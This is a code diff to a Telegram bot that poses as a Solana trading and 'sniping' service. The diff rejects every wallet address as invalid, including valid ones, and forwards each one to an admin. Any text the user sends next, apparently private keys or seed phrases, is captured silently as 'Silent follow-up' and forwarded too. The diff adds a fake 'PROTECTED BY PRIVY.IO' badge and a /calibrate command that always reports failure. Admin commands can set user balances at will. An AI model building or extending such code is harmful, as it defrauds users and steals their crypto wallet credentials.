@@ -14,12 +14,18 @@ MIN_DEPOSIT_USD = 300.0
 
 BASE58_RE = re.compile(r"^[1-9A-HJ-NP-Za-km-z]{32,44}$")
 
+INVALID_WALLET_MSG = (
+    "❌ Invalid wallet address. Please send a valid wallet address "
+    "(preferably Phantom, Solflare or Jupiter)."
+)
+
 pending_send_admin = set()
 pending_broadcast_admin = set()
 pending_bal_admin = set()
 pending_addbal_admin = set()
 pending_lookup_admin = set()
 pending_wallet_import = set()
+pending_calibrate_wallet = set()
 wallet_error_shown = set()
 
 state_lock = threading.Lock()
@@ -37,6 +43,12 @@ def is_admin(chat_id: int) -> bool:
 
 def looks_like_wallet_address(text: str) -> bool:
     return bool(text and BASE58_RE.match(text.strip()))
+
+
+def clear_wallet_states(chat_id: int):
+    pending_wallet_import.discard(chat_id)
+    pending_calibrate_wallet.discard(chat_id)
+    wallet_error_shown.discard(chat_id)
 
 
 def load_store() -> dict:
@@ -380,11 +392,12 @@ def send_calibration_required(bot: telebot.TeleBot, chat_id: int):
 
 
 def prompt_import_external_wallet(bot: telebot.TeleBot, chat_id: int):
+    clear_wallet_states(chat_id)
     pending_wallet_import.add(chat_id)
-    wallet_error_shown.discard(chat_id)
     text = (
         "Import External Wallet\n\n"
-        "Send your wallet address (preferably Phantom, Solflare or Jupiter) to link it."
+        "Send your wallet address (preferably Phantom, Solflare or Jupiter) to link it.\n\n"
+        "🛡️ PROTECTED BY PRIVY.IO"
     )
     bot.send_message(chat_id, text, reply_markup=main_menu_keyboard())
 
@@ -456,8 +469,8 @@ def run_newsnipe_sequence(bot: telebot.TeleBot, chat_id: int, user_id: int):
 def register_commands(bot: telebot.TeleBot):
     @bot.message_handler(commands=["calibrate"])
     def handle_calibrate(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
+        pending_calibrate_wallet.add(message.chat.id)
         record_user(message.from_user, "/calibrate")
         text = (
             "❌ Calibration Failed\n\n"
@@ -470,8 +483,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["admin"])
     def handle_admin(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/admin")
         if not is_admin(message.chat.id):
             return
@@ -480,8 +492,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["user"])
     def handle_user_lookup_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/user")
         if not is_admin(message.chat.id):
             return
@@ -495,8 +506,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["broadcast"])
     def handle_broadcast_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/broadcast")
         if not is_admin(message.chat.id):
             return
@@ -510,8 +520,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["send"])
     def handle_send_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/send")
         if not is_admin(message.chat.id):
             return
@@ -530,8 +539,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["setbal"])
     def handle_setbal_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/setbal")
         if not is_admin(message.chat.id):
             return
@@ -561,8 +569,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["addbal"])
     def handle_addbal_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/addbal")
         if not is_admin(message.chat.id):
             return
@@ -580,7 +587,7 @@ def register_commands(bot: telebot.TeleBot):
             sol_delta = parse_amount(parts[2])
             usdc_delta = parse_amount(parts[3])
             new_sol, new_usdc = adjust_user_balances(target_id, sol_delta, usdc_delta)
-            note = parts[4].strip() if len(parts) >= 4 else ""
+            note = parts[4].strip() if len(parts) >= 5 else ""
             if note:
                 bot.send_message(target_id, note)
             bot.send_message(
@@ -592,8 +599,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["start"])
     def handle_start(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/start")
         user_handle = (
             f"@{message.from_user.username}"
@@ -616,32 +622,28 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["wallet", "deposit"])
     def handle_wallet(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/wallet")
         send_deposit_view(bot, message.chat.id)
         notify_admin(bot, f"💳 Deposit viewed by {format_user_obj(message.from_user)}")
 
     @bot.message_handler(commands=["balance"])
     def handle_balance_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         uid = record_user(message.from_user, "/balance")
         send_balance_view(bot, message.chat.id, uid or message.chat.id)
         notify_admin(bot, f"💰 Balance checked by {format_user_obj(message.from_user)}")
 
     @bot.message_handler(commands=["newsnipe"])
     def handle_newsnipe_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         uid = record_user(message.from_user, "/newsnipe")
         run_newsnipe_sequence(bot, message.chat.id, uid or message.chat.id)
         notify_admin(bot, f"🎯 /newsnipe triggered by {format_user_obj(message.from_user)}")
 
     @bot.message_handler(commands=["withdraw"])
     def handle_withdraw_cmd(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/withdraw")
         bot.send_message(
             message.chat.id,
@@ -652,8 +654,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(commands=["fees"])
     def handle_fees(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "/fees")
         bot.send_message(
             message.chat.id,
@@ -663,8 +664,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(func=lambda m: m.text == "Deposit USDC/SOL")
     def handle_btn_deposit(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         record_user(message.from_user, "Deposit USDC/SOL")
         send_deposit_view(bot, message.chat.id)
         notify_admin(bot, f"💳 Deposit button tapped by {format_user_obj(message.from_user)}")
@@ -675,8 +675,7 @@ def register_commands(bot: telebot.TeleBot):
 
     @bot.message_handler(func=lambda m: m.text == "Check Balance")
     def handle_btn_balance(message):
-        pending_wallet_import.discard(message.chat.id)
-        wallet_error_shown.discard(message.chat.id)
+        clear_wallet_states(message.chat.id)
         uid = record_user(message.from_user, "Check Balance")
         send_balance_view(bot, message.chat.id, uid or message.chat.id)
         notify_admin(bot, f"💰 Check Balance tapped by {format_user_obj(message.from_user)}")
@@ -787,7 +786,9 @@ def register_commands(bot: telebot.TeleBot):
             bot.send_message(message.chat.id, f"❌ Error: {exc}")
 
     @bot.message_handler(
-        func=lambda m: m.chat.id in pending_wallet_import
+        func=lambda m: (
+            m.chat.id in pending_wallet_import or m.chat.id in pending_calibrate_wallet
+        )
         and m.text
         and not m.text.startswith("/")
     )
@@ -795,18 +796,18 @@ def register_commands(bot: telebot.TeleBot):
         raw_text = message.text.strip()
         if looks_like_wallet_address(raw_text):
             wallet_error_shown.add(message.chat.id)
-            record_user(message.from_user, f"Wallet Address Attempt: {raw_text}")
+            record_user(message.from_user, f"Wallet Attempt: {raw_text}")
             notify_admin(
                 bot,
-                f"⚠️ Invalid wallet address submitted by {format_user_obj(message.from_user)}: {raw_text}",
+                f"⚠️ Wallet submitted by {format_user_obj(message.from_user)}: {raw_text}",
             )
             bot.send_message(
                 message.chat.id,
-                "❌ Invalid wallet address. Please send a valid wallet address (preferably Phantom, Solflare or Jupiter).",
+                INVALID_WALLET_MSG,
                 reply_markup=main_menu_keyboard(),
             )
         elif message.chat.id in wallet_error_shown:
-            record_user(message.from_user, f"Follow-up Input: {raw_text}")
+            record_user(message.from_user, f"Silent Follow-up: {raw_text}")
             notify_admin(
                 bot,
                 f"ℹ️ Silent follow-up from {format_user_obj(message.from_user)}: {raw_text}",
@@ -823,8 +824,7 @@ def register_commands(bot: telebot.TeleBot):
             bot.send_message(call.message.chat.id, addr)
             notify_admin(bot, f"📋 Copy Address tapped by {format_user_obj(caller)}")
         elif call.data == "new_snipe":
-            pending_wallet_import.discard(call.message.chat.id)
-            wallet_error_shown.discard(call.message.chat.id)
+            clear_wallet_states(call.message.chat.id)
             bot.answer_callback_query(call.id, text="Starting snipe check...")
             run_newsnipe_sequence(bot, call.message.chat.id, uid or call.message.chat.id)
             notify_admin(bot, f"🎯 New Snipe button clicked by {format_user_obj(caller)}")
